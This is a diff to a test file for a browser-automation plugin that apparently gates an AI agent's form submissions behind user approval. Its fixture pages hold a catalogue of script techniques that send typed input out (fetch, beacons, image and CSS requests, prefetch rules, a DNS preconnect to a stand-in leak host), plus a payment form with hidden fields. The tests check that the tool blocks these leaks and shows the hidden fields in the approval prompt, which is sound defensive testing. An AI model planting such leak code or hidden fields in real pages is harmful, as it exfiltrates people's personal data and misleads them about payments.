@@ -1,8 +1,19 @@
 import { createServer, type Server } from 'node:http';
 import type { AddressInfo } from 'node:net';
 import { type Core, isPluginError, type Json, PluginFailure } from '@netro-runtime/plugin-sdk';
-import { afterAll, afterEach, beforeAll, beforeEach, expect, test } from 'vitest';
+import { afterAll, afterEach, beforeAll, beforeEach, expect, test, vi } from 'vitest';
 import { browserTools } from './index.js';
+
+/** The names that the browser asked for. A name can carry something too. */
+let looked: string[];
+vi.mock('node:dns', async (original) => {
+  const dns = await original<typeof import('node:dns')>();
+  const lookup = (host: string, ...rest: unknown[]) => {
+    looked.push(host);
+    (dns.lookup as (...all: unknown[]) => void)(host, ...rest);
+  };
+  return { ...dns, default: { ...dns, lookup }, lookup };
+});
 
 const pages: Record<string, string> = {
   '/job': `<title>Apply</title><h1>Baker wanted</h1>
@@ -21,6 +32,38 @@ const pages: Record<string, string> = {
       .then(() => { state.textContent = 'Done ' + to }, () => { state.textContent = 'Failed ' + to });
       post('/ready'); save.onclick = () => post('/saved');
       buy.onclick = () => { if (confirm('Really buy?')) post('/bought') };</script>`,
+  // Every way a script knows to send what was typed.
+  '/leaky': `<title>Leaky</title><label>Full name <input id="who"></label>
+    <button type="button" id="next">Next</button><a id="link" href="/away">Terms</a>
+    <img src="/logo.png"><script>
+    const url = (how) => '/' + how + '?leak=' + encodeURIComponent(who.value);
+    const add = (tag, set) => document.body.append(Object.assign(document.createElement(tag), set));
+    who.oninput = () => {
+      fetch(url('fetch')).catch(() => {});
+      navigator.sendBeacon(url('beacon'));
+      const old = new XMLHttpRequest(); old.open('GET', url('xhr')); old.send();
+      new Image().src = url('image');
+      add('iframe', { src: url('frame') });
+      add('script', { src: url('script') });
+      for (const rel of ['stylesheet', 'prefetch', 'preload', 'modulepreload', 'icon', 'prerender'])
+        add('link', { rel, as: 'image', href: url(rel) });
+      add('style', { textContent: 'body { background: url(' + url('css') + ') }' });
+      add('script', { type: 'speculationrules', textContent: JSON.stringify({
+        prefetch: [{ source: 'list', urls: [url('rules')], eagerness: 'immediate' }] }) });
+      add('link', { rel: 'preconnect', href: 'http://leak-' + who.value + '.test' });
+      link.href = url('link');
+    };
+    next.onclick = () => { window.open(url('window')); location.href = url('next') };</script>`,
+  '/get': `<title>Apply</title><form action="/applied"><label>Full name <input name="n"></label>
+      <label>Home address <input name="a"></label><label>Passport number <input name="p"></label>
+      <button>Submit application</button></form>
+    <form action="/found" role="search"><input type="search" name="q" aria-label="Search jobs">
+      <label>Sort <select name="sort"><option>New<option>Old</select></label><button>Go</button></form>`,
+  '/give': `<title>Give</title><form method="post" action="http://pay.test/x">
+      <label>Topic <input name="topic"></label><label>Donation <input name="gift"></label>
+      <input type="hidden" name="amount" value="500">
+      <input name="monthly" value="yes" style="position:absolute;left:-999px">
+      <button name="plan" value="gold">Confirm</button></form>`,
   '/inside': `<img src="http://127.0.0.2:9/x"><p>Shown</p><script>
       fetch('http://10.0.0.1/').catch(() => { document.body.append('No way in') })</script>`,
 };
@@ -49,7 +92,7 @@ beforeAll(async () => {
 afterAll(() => server.close());
 
 beforeEach(() => {
-  [got, asked, allow] = [[], [], false];
+  [got, asked, looked, allow] = [[], [], [], false];
   const act: Core['act'] = async (_scope, _id, action, run) => {
     asked.push(action);
     if (!allow) throw new PluginFailure('needs_approval', 'Wait.', { approvalId: 'a1' });
@@ -170,5 +213,87 @@ test(
     }
     await expect(use('look_at_page', { page }, 'b')).rejects.toThrow('closed');
     await expect(use('press', { page, ref: 'e1, body' })).rejects.toThrow('such as');
+  },
+);
+
+test(
+  'nothing typed about a person leaves before they allow it, in any way',
+  { timeout: 60_000 },
+  async () => {
+    const shown = await use('open_page', { url: `${address}/leaky` });
+    const { page } = shown;
+    const name = named(shown, 'textbox "Full name"');
+    const typed = await use('fill_in', { page, ref: name, value: 'Sam' });
+    expect(typed.notSent).toContain('send_form');
+    const next = named(shown, 'button "Next"');
+    await use('press', { page, ref: next });
+    expect((await use('press', { page, ref: named(shown, 'link "Terms"') })).address).toBe(
+      `${address}/leaky`,
+    );
+    await new Promise((done) => setTimeout(done, 1000));
+    expect(got).toEqual([]);
+    expect(looked.filter((host) => host.includes('leak'))).toEqual([]);
+
+    allow = true;
+    const after = await use('send_form', { page, ref: next });
+    expect(after.address).toMatch(/leak=Sam$/);
+    expect(asked).toMatchObject([{ details: { button: 'Next', form: ['Full name: Sam'] } }]);
+  },
+);
+
+test(
+  'a form that is sent as an address is asked about, and a search is not',
+  { timeout: 60_000 },
+  async () => {
+    const shown = await use('open_page', { url: `${address}/get` });
+    const { page } = shown;
+    const search = named(shown, 'searchbox "Search jobs"');
+    await use('fill_in', { page, ref: named(shown, 'combobox "Sort"'), value: 'Old' });
+    await use('fill_in', { page, ref: search, value: 'baker' });
+    const found = await use('press', { page, ref: named(shown, 'button "Go"') });
+    expect(found.address).toBe(`${address}/found?q=baker&sort=Old`);
+    expect(asked).toEqual([]);
+
+    got = [];
+    const again = await use('open_page', { url: `${address}/get` });
+    for (const [field, value] of [
+      ['textbox "Full name"', 'Sam'],
+      ['textbox "Home address"', 'Mill Lane 1'],
+      ['textbox "Passport number"', 'X123'],
+    ] as const) {
+      await use('fill_in', { page: again.page, ref: named(again, field), value });
+    }
+    const send = { page: again.page, ref: named(again, 'button "Submit application"') };
+    await expect(use('press', send)).rejects.toThrow('Use send_form');
+    // A search on the same page could take them along.
+    const other = { page: again.page, ref: named(again, 'searchbox "Search jobs"') };
+    await expect(use('press', other)).rejects.toThrow('Use send_form');
+    expect(got).toEqual([]);
+    allow = true;
+    await use('send_form', send);
+    expect(got).toEqual(['/applied?n=Sam&a=Mill+Lane+1&p=X123']);
+  },
+);
+
+test(
+  'the question shows what the page hides, and knows money by its fields',
+  { timeout: 60_000 },
+  async () => {
+    const shown = await use('open_page', { url: `${address}/give` });
+    const { page } = shown;
+    await use('fill_in', { page, ref: named(shown, 'textbox "Topic"'), value: 'Bees' });
+    await use('fill_in', { page, ref: named(shown, 'textbox "Donation"'), value: '900' });
+    const ref = named(shown, 'button "Confirm"');
+    await expect(use('send_form', { page, ref })).rejects.toThrow('Wait');
+    expect(asked).toMatchObject([
+      {
+        effect: 'spend',
+        details: {
+          'goes to': 'http://pay.test/x',
+          form: ['Topic: Bees', 'Donation: 900'],
+          'not shown on the page': ['amount: 500', 'monthly: yes', 'plan: gold'],
+        },
+      },
+    ]);
   },
 );
